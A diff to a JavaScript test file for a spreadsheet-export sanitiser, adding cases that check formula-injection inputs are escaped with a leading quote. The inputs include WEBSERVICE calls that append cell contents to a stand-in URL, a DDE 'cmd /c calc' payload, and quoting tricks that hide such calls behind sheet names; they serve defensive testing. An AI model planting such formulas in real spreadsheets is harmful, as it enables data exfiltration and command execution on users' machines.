@@ -11,6 +11,12 @@ test("cells: numbers stay numbers, sums work, anything that reaches outside beco
   for (const bad of ['=WEBSERVICE("http://x/"&A1)', "=cmd|' /c calc'!A0", '=HYPERLINK("http://x",1)', "='[other.xlsx]S'!A1", "@SUM(1)", "+1+cmd", '=IMAGE ("http://x")', "=IF(1,WEBSERVICE (A1))", "=_xlfn.WEBSERVICE(A1)"]) {
     assert.equal(cell(bad, { sheet: true }), `'${bad}`, bad);
   }
+  assert.equal(cell("='Plan 2026'!B2*2", { sheet: true }), "='Plan 2026'!B2*2");
+  for (const hidden of [`=IF(1,'a"b'!C5,0)+WEBSERVICE("http://x/?"&A1)`, `='a"'!A1+WEBSERVICE("x")`, `=SUM('[o.xlsx]S'!A1)`, `=SUM("a)`, `=IF(1,'it''s"'!A1)&WEBSERVICE("x")`]) {
+    assert.equal(cell(hidden, { sheet: true }), `'${hidden}`, hidden);
+  }
+  assert.equal(plan("workbook", { sheets: [{ name: `a"b'c`, rows: [["x"]] }] }).sheets[0].name, "a b c");
+  for (const f of ["a.csv", "a.rtf", "a.doc", "a.xls"]) assert.equal(appFor(f), undefined, f);
 });
 
 test("charts need a number for every label", () => {
